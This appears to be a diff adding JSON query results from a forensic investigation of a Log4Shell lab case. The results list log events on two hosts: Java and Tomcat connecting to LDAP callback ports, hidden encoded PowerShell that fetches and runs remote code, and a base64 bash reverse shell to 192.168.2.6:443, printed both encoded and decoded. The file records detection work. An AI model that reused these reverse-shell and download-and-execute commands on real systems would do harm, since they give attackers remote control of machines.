@@ -1,0 +1,224 @@
+{
+ "case": "C5-log4shell",
+ "ran": "2026-12-24 16:12 UTC",
+ "queries": {
+  "also": {
+   "sha256": "900763e09ac0913856201bb58873918ff52f8986d049a140d5e50d8ef0521889",
+   "rows": [
+    {
+     "FileId": "c667b9e7e3a7969e",
+     "EventIndex": 79,
+     "TimeCreated": "2022-05-11T18:10:33.000Z",
+     "Computer": "UBUNTU5",
+     "EventID": null,
+     "EventRecordID": null,
+     "Shows": "/bin/bash started: whoami"
+    }
+   ]
+  },
+  "files": {
+   "sha256": "460ce50be368a897005739d26876394ae4661931f4c30920c0cb75af7f0a1273",
+   "rows": [
+    {
+     "FileId": "7982120483aacfc5",
+     "Events": 5,
+     "First": "2022-05-11T18:09:38.868Z",
+     "Last": "2022-05-11T18:09:38.868Z",
+     "OddDates": 0,
+     "BitsEvents": 0
+    },
+    {
+     "FileId": "c667b9e7e3a7969e",
+     "Events": 93,
+     "First": "2022-05-11T18:10:20.000Z",
+     "Last": "2022-05-11T18:10:33.000Z",
+     "OddDates": 0,
+     "BitsEvents": 0
+    },
+    {
+     "FileId": "20ca2d3371daca5b",
+     "Events": 50,
+     "First": "2022-05-11T18:10:21.000Z",
+     "Last": "2022-05-11T18:10:33.000Z",
+     "OddDates": 0,
+     "BitsEvents": 0
+    },
+    {
+     "FileId": "959e1c5c8f84f843",
+     "Events": 39,
+     "First": "2022-05-13T08:54:05.210Z",
+     "Last": "2022-05-13T08:54:11.657Z",
+     "OddDates": 0,
+     "BitsEvents": 0
+    },
+    {
+     "FileId": "69ce1f900d72243f",
+     "Events": 487,
+     "First": "2022-05-13T08:54:06.347Z",
+     "Last": "2022-05-13T08:54:11.910Z",
+     "OddDates": 0,
+     "BitsEvents": 0
+    }
+   ]
+  },
+  "J1": {
+   "sha256": "e4879ae13b9ddfa9bdd8df4be7d6b7d0864d37cb1b2c6a24dbda730e1080b39d",
+   "rows": [
+    {
+     "FileId": "7982120483aacfc5",
+     "EventIndex": 0,
+     "TimeCreated": "2022-05-11T18:09:38.868Z",
+     "Computer": "UBUNTU5",
+     "EventID": null,
+     "EventRecordID": null,
+     "Shows": "java -> 192.168.2.6:8888"
+    },
+    {
+     "FileId": "7982120483aacfc5",
+     "EventIndex": 1,
+     "TimeCreated": "2022-05-11T18:09:38.868Z",
+     "Computer": "UBUNTU5",
+     "EventID": null,
+     "EventRecordID": null,
+     "Shows": "java -> 192.168.2.6:1389"
+    },
+    {
+     "FileId": "c667b9e7e3a7969e",
+     "EventIndex": 5,
+     "TimeCreated": "2022-05-11T18:10:21.000Z",
+     "Computer": "UBUNTU5",
+     "EventID": null,
+     "EventRecordID": null,
+     "Shows": "/usr/lib/jvm/java-8-openjdk-amd64/jre/bin/java -> 192.168.2.6:1389"
+    },
+    {
+     "FileId": "c667b9e7e3a7969e",
+     "EventIndex": 6,
+     "TimeCreated": "2022-05-11T18:10:21.000Z",
+     "Computer": "UBUNTU5",
+     "EventID": null,
+     "EventRecordID": null,
+     "Shows": "java -> 192.168.2.6:8888"
+    },
+    {
+     "FileId": "959e1c5c8f84f843",
+     "EventIndex": 15,
+     "TimeCreated": "2022-05-13T08:54:07.507Z",
+     "Computer": "WORKSTATION5",
+     "EventID": 5156,
+     "EventRecordID": null,
+     "Shows": "\\device\\harddiskvolume2\\programdata\\chocolatey\\lib\\tomcat\\tools\\apache-tomcat-9.0.62\\bin\\tomcat9.exe -> 192.168.3.5:1389"
+    },
+    {
+     "FileId": "69ce1f900d72243f",
+     "EventIndex": 35,
+     "TimeCreated": "2022-05-13T08:54:08.517Z",
+     "Computer": "WORKSTATION5",
+     "EventID": 3,
+     "EventRecordID": null,
+     "Shows": "C:\\ProgramData\\chocolatey\\lib\\Tomcat\\tools\\apache-tomcat-9.0.62\\bin\\tomcat9.exe -> 192.168.3.5:1389"
+    }
+   ]
+  },
+  "J2": {
+   "sha256": "13838d4841c69eebf5c37b6b3981b31b834a4c8b1704ee288b0902b179df947a",
+   "rows": [
+    {
+     "FileId": "20ca2d3371daca5b",
+     "EventIndex": 5,
+     "TimeCreated": "2022-05-11T18:10:22.000Z",
+     "Computer": "UBUNTU5",
+     "EventID": null,
+     "EventRecordID": null,
+     "Shows": "account tomcat started: bash -c \"{echo,YmFzaCAtaSA+JiAvZGV2L3RjcC8xOTIuMTY4LjIuNi80NDMgMD4mMQo=}|{base64,-d}|{bash,-i}\"",
+     "Decoded": "bash -i >& /dev/tcp/192.168.2.6/443 0>&1\n"
+    },
+    {
+     "FileId": "c667b9e7e3a7969e",
+     "EventIndex": 7,
+     "TimeCreated": "2022-05-11T18:10:22.000Z",
+     "Computer": "UBUNTU5",
+     "EventID": null,
+     "EventRecordID": null,
+     "Shows": "/usr/lib/jvm/java-8-openjdk-amd64/jre/bin/java started: bash -c {echo,YmFzaCAtaSA+JiAvZGV2L3RjcC8xOTIuMTY4LjIuNi80NDMgMD4mMQo=}|{base64,-d}|{bash,-i}",
+     "Decoded": "bash -i >& /dev/tcp/192.168.2.6/443 0>&1\n"
+    },
+    {
+     "FileId": "959e1c5c8f84f843",
+     "EventIndex": 16,
+     "TimeCreated": "2022-05-13T08:54:08.420Z",
+     "Computer": "WORKSTATION5",
+     "EventID": 4688,
+     "EventRecordID": null,
+     "Shows": "C:\\ProgramData\\chocolatey\\lib\\Tomcat\\tools\\apache-tomcat-9.0.62\\bin\\tomcat9.exe started: powershell.exe -NonI -W Hidden -NoP -Exec Bypass -Enc <long encoded text removed>",
+     "Decoded": ""
+    },
+    {
+     "FileId": "69ce1f900d72243f",
+     "EventIndex": 27,
+     "TimeCreated": "2022-05-13T08:54:08.437Z",
+     "Computer": "WORKSTATION5",
+     "EventID": 1,
+     "EventRecordID": null,
+     "Shows": "C:\\ProgramData\\chocolatey\\lib\\Tomcat\\tools\\apache-tomcat-9.0.62\\bin\\tomcat9.exe started: powershell.exe -NonI -W Hidden -NoP -Exec Bypass -Enc <long encoded text removed>",
+     "Decoded": ""
+    }
+   ]
+  },
+  "J3-near": {
+   "sha256": "d467f5422011fcae6666b9c970a579963d105a8d0b2e4621d5754ddfcbb9a754",
+   "rows": [
+    {
+     "FileId": "69ce1f900d72243f",
+     "EventIndex": 27,
+     "TimeCreated": "2022-05-13T08:54:08.437Z",
+     "Computer": "WORKSTATION5",
+     "EventID": 1,
+     "EventRecordID": null,
+     "Shows": "powershell.exe as NT AUTHORITY\\LOCAL SERVICE, decoded command contains: WebClient DownloadData /news.php IEX address http://192.168.3.5:443 (no TCPClient)"
+    },
+    {
+     "FileId": "959e1c5c8f84f843",
+     "EventIndex": 34,
+     "TimeCreated": "2022-05-13T08:54:09.477Z",
+     "Computer": "WORKSTATION5",
+     "EventID": 5156,
+     "EventRecordID": null,
+     "Shows": "\\device\\harddiskvolume2\\windows\\system32\\windowspowershell\\v1.0\\powershell.exe -> 192.168.3.5:443"
+    },
+    {
+     "FileId": "69ce1f900d72243f",
+     "EventIndex": 447,
+     "TimeCreated": "2022-05-13T08:54:10.627Z",
+     "Computer": "WORKSTATION5",
+     "EventID": 3,
+     "EventRecordID": null,
+     "Shows": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe as NT AUTHORITY\\LOCAL SERVICE -> 192.168.3.5:443"
+    }
+   ]
+  },
+  "J3": {
+   "sha256": "50e19cea997227ec9f096a958e1b31bcd20e478411bd4c2f55570b96bd6354c0",
+   "rows": [
+    {
+     "FileId": "7982120483aacfc5",
+     "EventIndex": 3,
+     "TimeCreated": "2022-05-11T18:09:38.868Z",
+     "Computer": "UBUNTU5",
+     "EventID": null,
+     "EventRecordID": null,
+     "Shows": "bash -> 192.168.2.6:443"
+    },
+    {
+     "FileId": "c667b9e7e3a7969e",
+     "EventIndex": 32,
+     "TimeCreated": "2022-05-11T18:10:22.000Z",
+     "Computer": "UBUNTU5",
+     "EventID": null,
+     "EventRecordID": null,
+     "Shows": "bash -> 192.168.2.6:443"
+    }
+   ]
+  }
+ }
+}
